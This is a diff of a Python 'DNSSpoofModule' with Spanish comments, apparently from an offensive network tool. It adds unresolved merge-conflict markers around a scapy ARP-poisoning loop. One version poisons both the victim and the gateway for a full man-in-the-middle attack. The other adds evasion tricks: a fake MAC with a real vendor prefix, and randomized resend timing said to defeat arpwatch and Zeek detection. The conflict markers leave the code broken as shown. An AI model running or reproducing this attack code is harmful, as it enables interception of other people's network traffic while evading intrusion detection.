@@ -13,7 +13,10 @@ Flujo completo:
 
 import threading
 import time
+<<<<<<< HEAD
 import random
+=======
+>>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
 import subprocess
 import socket
 import socketserver
@@ -287,6 +290,7 @@ class DNSSpoofModule:
     # ─── ARP Poisoning ────────────────────────────────────────────────────────
 
     def _arp_loop(self, write_callback):
+<<<<<<< HEAD
         """ARP Spoofing bidireccional mejorado con evasión IDS.
 
         Mejoras respecto a la versión básica:
@@ -298,6 +302,11 @@ class DNSSpoofModule:
         """
         try:
             from scapy.all import Ether, ARP, Padding, sendp
+=======
+        """ARP Spoofing bidireccional: envenena víctima Y gateway para MITM completo."""
+        try:
+            from scapy.all import Ether, ARP, sendp
+>>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         except ImportError:
             write_callback("✗ Scapy no disponible — ARP Spoofing omitido.\n")
             return
@@ -322,6 +331,7 @@ class DNSSpoofModule:
         self._victim_mac_real = mac_victima
         self._gw_mac_real = mac_gateway
 
+<<<<<<< HEAD
         # ── MAC de ataque con OUI de fabricante real ──────────────────────────
         # Sustituye el uso de la MAC del sistema por una con OUI conocido.
         # Las MACs LAA (02:xx, 06:xx...) son marcadas en rojo por Wireshark/Zeek
@@ -376,16 +386,46 @@ class DNSSpoofModule:
             if i < 1:
                 time.sleep(0.18)
         write_callback("✔ ARP Spoofing bidireccional activo (Dual-Vector + OUI Realista).\n")
+=======
+        write_callback(f"✔ MAC víctima  : {mac_victima}\n")
+        write_callback(f"✔ MAC gateway  : {mac_gateway or '(desconocida)'}\n")
+
+        # Paquetes de envenenamiento
+        # → A la víctima: "el gateway está en TU MAC" (le hacemos creer que somos el router)
+        pkt_victima = (
+            Ether(dst=mac_victima) /
+            ARP(op=2, pdst=ip_victima, hwdst=mac_victima,
+                psrc=gw)
+        )
+        # → Al gateway: "la víctima está en TU MAC" (le hacemos creer que somos la víctima)
+        if mac_gateway:
+            pkt_gateway = (
+                Ether(dst=mac_gateway) /
+                ARP(op=2, pdst=gw, hwdst=mac_gateway,
+                    psrc=ip_victima)
+            )
+        else:
+            pkt_gateway = None
+
+        write_callback("✔ ARP Spoofing bidireccional activo.\n")
+>>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         self.logger.log(f"[DNS/ARP] MITM → {ip_victima} ↔ {gw}", "warn")
 
         try:
             while _estado["dns"].is_set():
+<<<<<<< HEAD
                 sendp(_pkts_victima(), verbose=0)
                 if mac_gateway:
                     sendp(_pkts_gateway(), verbose=0)
                 # Jitter uniforme 8-18s (caché ARP Windows expira en ~30s)
                 # Elimina la firma de intervalo fijo de 2s que detecta arpwatch
                 time.sleep(random.uniform(8.0, 18.0))
+=======
+                sendp(pkt_victima, verbose=0)
+                if pkt_gateway:
+                    sendp(pkt_gateway, verbose=0)
+                time.sleep(2)
+>>>>>>> dea7042ecbd12bc4a834de86457ffd46b262f3fe
         except Exception as e:
             write_callback(f"✗ ARP error: {e}\n")
         finally:
